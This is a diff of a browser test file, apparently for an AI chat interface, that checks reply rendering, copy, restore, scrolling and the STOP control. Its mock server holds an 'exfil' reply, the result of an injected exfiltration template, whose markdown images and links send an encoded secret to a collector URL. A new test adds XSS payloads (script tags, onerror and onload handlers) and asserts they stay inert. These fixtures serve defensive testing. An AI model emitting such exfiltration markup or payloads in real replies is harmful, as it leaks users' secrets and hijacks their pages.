@@ -45,6 +45,7 @@ let loopFixture=null;
 let tuneHeld=false; // the model speed measurement owns the model: status says so and /api/chat refuses; 'json' answers 409 instead of the server's stream error
 const headerState='["openAnalytics","openDeliveries","openSchedules"].filter(id=>!document.getElementById(id).hidden).join()';
 const sessions = new Map(); const requests=[]; let sequence=0, mode='normal', tokens=2, summaryTokens=0;
+let replyText=''; // mode 'text' answers with this
 let browseJob=null,browseJobsUnsupported=false;
 const BROWSE_SHA='0c660580e53fdf0cfad3d0c05fb1b250813afb0c574f412ebe6c41c5c7790b3b';
 let memoryEnabled=false, structuredOpen=true;
@@ -368,7 +369,7 @@ const server=createServer(async(req,res)=>{
   if(mode==='failure'){reply({detail:{code:'HARNESS_LLM_ERROR',message:'failure fixture'}},502);return;}
   // The filled-in form of an injected exfiltration template (#901): yara-gate passes it, so rendering must make it inert.
   if(mode==='exfil'){reply({reply:'EXFIL_REPLY Here is your summary. ![a]('+collectorBase+'/md.png?d=c2stbGl2ZS1zZWNyZXQ) <img src="'+collectorBase+'/raw.png?d=secret"> <link rel="stylesheet" href="'+collectorBase+'/raw.css">',session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:2},known_completion_tokens:2,tally:{total:3}});return;}
-  const chat={reply:mode==='done'?'GOAL_DONE':mode==='repeat'?'same':'reply '+requests.length,session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:tokens},known_completion_tokens:tokens+summaryTokens,tally:{total:tokens}};
+  const chat={reply:mode==='text'?replyText:mode==='done'?'GOAL_DONE':mode==='repeat'?'same':'reply '+requests.length,session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:tokens},known_completion_tokens:tokens+summaryTokens,tally:{total:tokens}};
   if(sessions.has(body.session_id)) {
    const s=sessions.get(body.session_id); s.tokens.total+=1+tokens; chat.tally={...s.tokens};
   }
@@ -774,6 +775,118 @@ try {
  await evaluate('closeHtmlEditor(true)');
  await pause(500);
  assert.deepEqual(exfilHits,[],'rendering a reply or a preview must make no request: '+exfilHits.join(', '));
+
+ // #1418 1B: finished replies are readable, built from text only, and the same after a restore.
+ {
+  const last='[...document.querySelectorAll("#stream .msg.agent")].at(-1)';
+  const say=async text=>{replyText=text;mode='text';await send('render this');mode='normal';};
+  const code='fn main() {\n    println!("<b>hi</b>");\n\n}';
+  const written=['Intro with `x < 1` and','a second line.','','1. first','2. second `code`','','   more on second','4. the gap stays','','- outer','  - inner','','```rust',...code.split('\n'),'```','','After **stars** and # hash.'].join('\n');
+  await say(written);
+  const shape=()=>evaluate(`(()=>{const m=${last};return {
+   kids:[...m.querySelector('.reply').children].map(n=>n.tagName),marks:[...m.querySelectorAll('.mark')].map(n=>n.textContent.trim()),
+   inline:[...m.querySelectorAll(':not(pre)>code')].map(n=>n.textContent),code:m.querySelector('pre code').textContent,label:m.querySelector('.code-head span').textContent,
+   nested:!!m.querySelector('ul ul'),second:m.querySelectorAll('ol li')[1].innerText,first:m.querySelector('p').innerText,last:[...m.querySelectorAll('.reply > p')].at(-1).textContent,
+   foreign:m.querySelectorAll('.reply :not(p,ul,ol,li,span,code,div,pre,button)').length};})()`);
+  const rendered=await shape();
+  assert.deepEqual(rendered.kids,['P','OL','UL','DIV','P']);
+  assert.deepEqual(rendered.marks,['1.','2.','4.','-','-'],'markers stay as the model wrote them');
+  assert.deepEqual(rendered.inline,['x < 1','code']);
+  assert.equal(rendered.code,code);assert.equal(rendered.label,'rust');assert.equal(rendered.nested,true);
+  assert.ok(rendered.second.includes('more on second'),rendered.second);
+  assert.equal(rendered.first,'Intro with x < 1 and\na second line.');
+  assert.equal(rendered.last,'After **stars** and # hash.','unsupported marks stay text');
+  assert.equal(rendered.foreign,0);
+  // Copy gives the exact source; a page that may not write the clipboard selects it instead.
+  await evaluate('window.copied=[];Object.defineProperty(navigator,"clipboard",{configurable:true,value:{writeText:async t=>{window.copied.push(t);}}})');
+  await evaluate(last+'.querySelector(".code-head button").click()');
+  await until(last+'.querySelector(".code-head button").textContent==="Copied"');
+  assert.deepEqual(await evaluate('window.copied'),[code]);
+  await evaluate('Object.defineProperty(navigator,"clipboard",{configurable:true,value:{writeText:async()=>{throw new Error("blocked");}}})');
+  await evaluate(last+'.querySelector(".code-head button").click()');
+  await until(last+'.querySelector(".code-head button").textContent.startsWith("Selected")');
+  assert.equal(await evaluate('getSelection().toString().trimEnd()'),code);
+  await evaluate('delete navigator.clipboard;getSelection().removeAllRanges()');
+
+  // The same renderer draws a restored reply.
+  const id='777777777777';
+  sessions.set(id,{session_id:id,goal:'',title:'restored',tokens:{total:0},messages:[{role:'user',text:'render this',content:'render this'},{role:'assistant',text:written,content:written}]});
+  await send('/session use '+id);
+  assert.deepEqual(await shape(),rendered,'a restored reply reads like the live one');
+  sessions.delete(id);await evaluate('setCurrentSession(null)');
+
+  // Markup, hostile labels and links are text wherever they stand, and request nothing.
+  const hostile='<img src="'+collectorBase+'/r1.png" onerror="window.pwned=1"><script>window.pwned=1</script>';
+  await say([hostile,'','- '+hostile,'','`'+hostile+'` ['+hostile+']('+collectorBase+'/r2)','','```'+hostile,hostile,'```','','~~~"><svg/onload=window.pwned=1>',hostile,'~~~'].join('\n'));
+  assert.equal(await evaluate(last+'.querySelectorAll("img,script,a,svg,link,iframe,style,[onerror],[onload],[href],[src]").length'),0);
+  assert.equal(await evaluate(last+'.textContent.split("window.pwned=1</script>").length-1'),7,'every copy stays visible');
+  await pause(200);
+  assert.equal(await evaluate('window.pwned'),undefined);assert.deepEqual(exfilHits,[]);
+
+  // Unfinished and oversized replies stay the text the model wrote; the worst shapes stay quick.
+  const open='```js\nnever `closed`\n\n\n- `a`\n    b';
+  await say('start `x`\n'+open);
+  assert.deepEqual(await evaluate('[...'+last+'.querySelectorAll(".reply > *")].map(n=>n.textContent)'),['start x',open]);
+  assert.equal(await evaluate(last+'.querySelectorAll("pre").length'),0);
+  // A fence may open on a marker line; one indented inside code is code.
+  const copies=async text=>{await say(text);return evaluate('[...'+last+'.querySelectorAll("pre code")].map(n=>n.textContent)');};
+  assert.deepEqual(await copies('1. ```bash\n   make\n   ```\n2. then `run`:\n\n   ```\n   ./app\n   ```\n\nText\n\n```\nb = 2\n```'),['make','./app','b = 2']);
+  assert.deepEqual(await evaluate('[...'+last+'.querySelector(".reply").children].map(n=>n.tagName)'),['OL','P','DIV']);
+  const shown='def doc():\n    """\n    ```\n    x\n    ```\n    """';
+  assert.deepEqual(await copies('```python\n'+shown+'\n```\nDone.'),[shown]);
+  assert.equal(await evaluate('typeof renderReply("x".repeat(REPLY_MAX_CHARS+1))'),'string');
+  const worst=await evaluate(`(()=>{const n=REPLY_MAX_CHARS,fill=unit=>unit.repeat(Math.floor(n/unit.length));
+   const runs=[];for(let k=1,total=0;total+k+1<n;total+=k+1,k++)runs.push('\`'.repeat(k));
+   const shapes={ticks:runs.join(' '),falling:runs.slice().reverse().join('\\n'),tildes:'~'.repeat(n-1)+'\`',span:'\` '+'a'.repeat(n-3)+'\`',fences:fill('\`\`\`\\n'),openers:fill('\`\`\`a\\n'),mixed:fill('~~~a\\n\`\`\`b\\n'),items:fill('- a\\n'),nested:fill('- - - - - - - - a\\n'),deep:fill('- a\\n  - b\\n    - c\\n      - \`\`\`\\n'),blank:fill('- a\\n\\n\\n'),pairs:fill('\`a\` ')};
+   return Object.entries(shapes).map(([name,text])=>{const t=performance.now();renderReply(text);return [name,Math.round(performance.now()-t)];});})()`);
+  console.log('Worst reply render times (ms): '+worst.map(([name,ms])=>name+' '+ms).join(', '));
+  for(const [name,ms] of worst)assert.ok(ms<3000,name+' took '+ms+' ms');
+
+  // A reader at the end follows new output; one reading earlier text is not moved.
+  const view=()=>evaluate('[Math.round(stream.scrollTop),streamAtEnd()]');
+  await say('line\n\n'.repeat(120));
+  assert.equal((await view())[1],true,'the reader who sent the message sees its reply');
+  const slow=async act=>{mode='stream';const turn=send('stream fixture');await until('!!document.querySelector("#stream").innerText.includes("STREAM_PARTIAL")');if(act)await evaluate(act);const mid=await view();await turn;mode='normal';return [mid,await view()];};
+  let [mid,end]=await slow();
+  assert.deepEqual([mid[1],end[1]],[true,true],'following continues to the finished reply');
+  [mid,end]=await slow('stream.scrollTop=200');
+  assert.deepEqual([mid,end],[[200,false],[200,false]],'reading earlier text is left alone');
+
+  // A gap the reader did not make is closed again: a later note, a smaller pane.
+  await evaluate('followStream();agent("noted",null,"line\\n".repeat(60))');
+  assert.equal((await view())[1],true,'a source note does not end following');
+  await evaluate('stream.style.maxHeight="200px"');await until('stream.clientHeight<=200&&streamAtEnd()');
+  await evaluate('stream.scrollTop-=150;stream.style.maxHeight="180px"');await pause(100);
+  await evaluate('sys("later")');assert.equal((await view())[1],false,'scrolling up does');
+  await evaluate('stream.style.maxHeight="";followStream()');
+
+  // STOP is there only while something runs, and stops it from the keyboard too.
+  assert.equal(await evaluate('document.getElementById("stopReply").hidden'),true);
+  const cancels=()=>requests.filter(r=>r[1]==='/api/chat/cancel').length;let cancelled=cancels();
+  mode='delay';const stopped=send('stop me');
+  await until('!document.getElementById("stopReply").hidden');
+  assert.equal(await evaluate('document.getElementById("stopReply").offsetParent!==null'),true);
+  await evaluate('document.getElementById("stopReply").focus()');
+  await call('Input.dispatchKeyEvent',{type:'keyDown',key:'Enter',code:'Enter',windowsVirtualKeyCode:13,text:'\r'});
+  await call('Input.dispatchKeyEvent',{type:'keyUp',key:'Enter',code:'Enter',windowsVirtualKeyCode:13});
+  await stopped;mode='normal';
+  assert.equal(cancels(),cancelled+1,'STOP cancels on the server too');
+  assert.equal(await evaluate('document.getElementById("stopReply").hidden'),true);
+  assert.equal(await evaluate('sendBtn.disabled'),false);
+  assert.equal(await evaluate('document.activeElement===input'),true,'focus returns to the composer');
+  await evaluate('loopState={remaining:2,total:3,auto:false,running:false};paintGoalLoop()');
+  assert.equal(await evaluate('document.getElementById("stopReply").hidden'),true,'a manual loop between turns runs nothing');
+  await evaluate('loopState=null;paintGoalLoop()');
+  await pause(600);
+  assert.equal(await evaluate('stream.innerText.includes("LATE_OLD_REPLY")'),false,'a stopped reply never lands');
+  // A refused logout aborts the turn too, and STOP goes with it.
+  mode='delay';logoutStatus=503;const cut=send('cut off by a logout');
+  await until('!document.getElementById("stopReply").hidden');
+  await evaluate('document.getElementById("hAuthLogout").click()');await cut;mode='normal';
+  await until('!sendBtn.disabled');logoutStatus=200;
+  assert.equal(await evaluate('document.getElementById("stopReply").hidden'),true,'nothing is left to stop');
+  assert.equal(pageErrors.length,0,'replies must not throw: '+pageErrors.join('; '));
+ }
 
  await send('/soul edit');assert.equal(await evaluate('document.getElementById("soulEditor").open'),true);
  await evaluate('document.getElementById("soulContent").value="BROWSER_PERSONA";document.getElementById("soulReason").value="Reviewed UI edit";document.getElementById("soulPreview").click()');
